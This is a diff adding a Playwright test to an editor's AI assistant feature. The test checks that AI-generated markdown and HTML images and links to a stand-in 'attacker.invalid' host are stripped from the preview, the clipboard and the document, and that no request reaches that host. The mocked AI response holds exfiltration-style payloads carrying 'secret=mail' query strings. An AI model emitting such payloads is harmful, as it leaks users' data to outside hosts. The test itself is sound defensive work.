@@ -60,3 +60,47 @@ test('the AI assistant summarizes a workspace page below the selection', async (
   await expect(blocks.filter({ hasText: 'Launch notes for the beta' })).toHaveCount(2);
   await expect(blocks.last()).toHaveText('Polished: Launch notes for the beta');
 });
+
+test('AI output cannot load remote resources in the preview, clipboard or document', async ({ page, context }) => {
+  const outbound: string[] = [];
+  page.on('request', (request) => {
+    if (request.url().includes('attacker.invalid')) outbound.push(request.url());
+  });
+  await page.route('**/api/ai/complete', (route) =>
+    route.fulfill({
+      json: {
+        text: [
+          '**Safe text**',
+          '![secret](https://attacker.invalid/collect?secret=mail)',
+          '<img src="https://attacker.invalid/raw?secret=mail">',
+          '[external](https://attacker.invalid/link?secret=mail)',
+          '[protocol relative](//attacker.invalid/link)',
+          '[local](/local)',
+        ].join('\n\n'),
+      },
+    }),
+  );
+  await context.grantPermissions(['clipboard-read', 'clipboard-write']);
+  await page.goto('/');
+  await page.getByTestId('template-blank').click();
+  await waitForSync(page);
+  await pickMenu(page, ['Tools', 'AI assistant…']);
+  await page.getByTestId('ai-prompt').fill('Write a note');
+  await page.getByTestId('ai-generate').click();
+
+  const result = page.getByTestId('ai-result');
+  await expect(result.locator('strong')).toHaveText('Safe text');
+  await expect(result.locator('img')).toHaveCount(0);
+  await expect(result.getByText('external')).not.toHaveAttribute('href');
+  await expect(result.getByText('protocol relative')).not.toHaveAttribute('href');
+  await expect(result.getByRole('link', { name: 'local' })).toHaveAttribute('href', '/local');
+  await page.getByRole('button', { name: 'Copy', exact: true }).click();
+  const copied = await page.evaluate(() => navigator.clipboard.readText());
+  expect(copied).not.toContain('attacker.invalid');
+  expect(copied).toContain('Safe text');
+  await page.getByTestId('ai-insert').click();
+  await expect(page.getByTestId('ai-dialog')).toBeHidden();
+  await expect(docEditor(page).locator('img')).toHaveCount(0);
+  await expect(docEditor(page).locator('a[href*="attacker.invalid"]')).toHaveCount(0);
+  expect(outbound).toEqual([]);
+});
